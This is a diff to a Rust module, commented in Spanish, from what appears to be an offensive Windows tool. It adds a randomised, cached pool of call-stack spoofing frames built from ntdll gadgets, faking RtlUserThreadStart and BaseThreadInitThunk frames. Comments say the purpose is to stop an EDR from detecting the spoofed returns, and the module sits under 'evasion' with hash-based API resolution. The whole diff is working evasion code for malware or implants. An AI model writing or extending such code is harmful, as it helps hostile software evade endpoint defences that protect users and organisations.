@@ -3,10 +3,20 @@ use crate::nt::memory::pattern_scan_mem::pdata_pattern_find_starting_at_rand_fun
 use crate::techniques::evasion::dinamic_api_resolution::{
     get_export_by_name_hash, get_kernel32_base, get_ntdll_base,
 };
+use crate::utils::pick_random_index;
+use std::sync::OnceLock;
+
+const SPOOF_POOL_SIZE: usize = 16;
 
 /*
 IDEAS PARA SER MAS ROBUSTOS:
 1. buscar patrones en mas dlls no solo ntdll
+*/
+
+/*
+CHANGELOG:
+
+Acabo de meter caching, si no se buscaban gadgets todo el rato y spoof pool que basicamente es un array de gadgets donde se utilizan de forma aleatoria
 */
 
 /*
@@ -45,7 +55,7 @@ IDEAS PARA SER MAS ROBUSTOS:
 */
 
 #[repr(C)]
-#[derive(Debug)]
+#[derive(Debug, Clone, Copy)]
 pub struct SpoofData {
     pub final_offset: usize, // size total del stack a spoofear
     pub pos1: usize,
@@ -69,7 +79,7 @@ pub struct SpoofData {
 }
 
 #[repr(C)]
-#[derive(Debug)]
+#[derive(Debug, Clone, Copy)]
 pub enum Reg {
     Rdi,
     Rsi,
@@ -82,7 +92,18 @@ pub struct Gadgets {
     pub anchor_register: Reg, // este sera el registro que usaremos para saltar a nuestro codigo
 }
 
-pub fn prepare_spoof_data() -> Result<SpoofData, String> {
+//la var esta en el heap para que se pueda sharear
+static SPOOF_POOL: OnceLock<Result<Vec<SpoofData>, String>> = OnceLock::new(); // he creado una pool de gadget gadges para que no se elija siempre el mismo
+
+pub fn prepare_spoof_data() -> Result<SpoofData, String> { // llamada que hacen todas las calls
+    let pool = SPOOF_POOL.get_or_init(build_spoof_pool); //inicializa o pilla el cacheo
+    match pool {
+        Ok(items) => Ok(items[pick_random_index(items.len())]),
+        Err(e) => Err(e.clone()),
+    }
+}
+
+fn build_spoof_pool() -> Result<Vec<SpoofData>, String> {
     let func1_hash: u32 = 0xec14be5f; // RtlUserThreadStart
     let func2_hash: u32 = 0x9941b145; // BaseThreadInitThunk
 
@@ -101,14 +122,6 @@ pub fn prepare_spoof_data() -> Result<SpoofData, String> {
     let fn_addr_1 = orig_fn_addr_1 + 0x21; // este es un detalle que no rompe la funcionalidad, simplemente es para evitar que el edr vea que el ret esta al principio de esa funcion (lo cual seria imposible al supuestamente haber entrado por un call)
     let fn_addr_2 = orig_fn_addr_2 + 0x14;
 
-    let gadgets = match prepare_gadget_spoof_data(ntdll_base) {
-        Some(gadgets) => gadgets,
-        None => return Err(String::from("Gadgets not found")),
-    };
-    let func4_addr_gadget_1 = gadgets.gadget_addr_1;
-    let func3_addr_gadget_2 = gadgets.gadget_addr_2;
-    let anchor_register = gadgets.anchor_register;
-
     let offset1 = match get_unwind_offsets(orig_fn_addr_1, ntdll_base) {
         Ok(Some(size)) => size as usize,
         _ => return Err(String::from("Failed to get offset1")),
@@ -117,49 +130,62 @@ pub fn prepare_spoof_data() -> Result<SpoofData, String> {
         Ok(Some(size)) => size as usize,
         _ => return Err(String::from("Failed to get offset2")),
     };
-    let offset3 = match get_unwind_offsets(func3_addr_gadget_2, ntdll_base) {
-        Ok(Some(size)) => size as usize,
-        _ => return Err(String::from("Failed to get offset3")),
-    };
-    let offset4 = match get_unwind_offsets(func4_addr_gadget_1, ntdll_base) {
-        Ok(Some(size)) => size as usize,
-        _ => return Err(String::from("Failed to get offset4")),
-    };
-    //posiciones de los returns de cada funcion spoofeada
-    let pos4 = 0;
-    let pos3 = pos4 + offset4 + 8; // se mete un + 8 dado que hay que contar con el ret que ocupa 8 bytes
-    let pos2 = pos3 + offset3 + 8;
-    let pos1 = pos2 + offset2 + 8;
 
-    let null_ret_offset = pos1 + offset1 + 8; // aqui metemos el null que servira para parar el unwinding (seria como un return null)
+    let mut pool = Vec::with_capacity(SPOOF_POOL_SIZE);
+    for _ in 0..SPOOF_POOL_SIZE {
+        let gadgets = match prepare_gadget_spoof_data(ntdll_base) {
+            Some(gadgets) => gadgets,
+            None => continue,
+        };
+        let func4_addr_gadget_1 = gadgets.gadget_addr_1;
+        let func3_addr_gadget_2 = gadgets.gadget_addr_2;
+        let anchor_register = gadgets.anchor_register;
 
-    let mut final_offset = pos1 + offset1 + 8;
-    final_offset = (final_offset + 15) & !15;
-    final_offset += 8;
+        let offset3 = match get_unwind_offsets(func3_addr_gadget_2, ntdll_base) {
+            Ok(Some(size)) => size as usize,
+            _ => continue,
+        };
+        let offset4 = match get_unwind_offsets(func4_addr_gadget_1, ntdll_base) {
+            Ok(Some(size)) => size as usize,
+            _ => continue,
+        };
 
-    let a5: usize = 0;
-    let a6: usize = 0;
-    let a7: usize = 0;
-    let a8: usize = 0;
+        //posiciones de los returns de cada funcion spoofeada
+        let pos4 = 0;
+        let pos3 = pos4 + offset4 + 8; // se mete un + 8 dado que hay que contar con el ret que ocupa 8 bytes
+        let pos2 = pos3 + offset3 + 8;
+        let pos1 = pos2 + offset2 + 8;
 
+        let null_ret_offset = pos1 + offset1 + 8; // aqui metemos el null que servira para parar el unwinding (seria como un return null)
 
-    Ok(SpoofData {
-        final_offset,
-        pos1,
-        fn_addr_1,
-        pos2,
-        fn_addr_2,
-        pos3,
-        fn_addr_3: func3_addr_gadget_2,
-        pos4,
-        fn_addr_4: func4_addr_gadget_1,
-        null_ret_offset,
-        a5,
-        a6,
-        a7,
-        a8,
-        anchor_register  
-    })
+        let mut final_offset = pos1 + offset1 + 8;
+        final_offset = (final_offset + 15) & !15;
+        final_offset += 8;
+
+        pool.push(SpoofData {
+            final_offset,
+            pos1,
+            fn_addr_1,
+            pos2,
+            fn_addr_2,
+            pos3,
+            fn_addr_3: func3_addr_gadget_2,
+            pos4,
+            fn_addr_4: func4_addr_gadget_1,
+            null_ret_offset,
+            a5: 0,
+            a6: 0,
+            a7: 0,
+            a8: 0,
+            anchor_register,
+        });
+    }
+
+    if pool.is_empty() {
+        return Err(String::from("Gadgets not found"));
+    }
+
+    Ok(pool)
 }
 
 pub fn prepare_gadget_spoof_data(dll_base: *const u8) -> Option<Gadgets> {
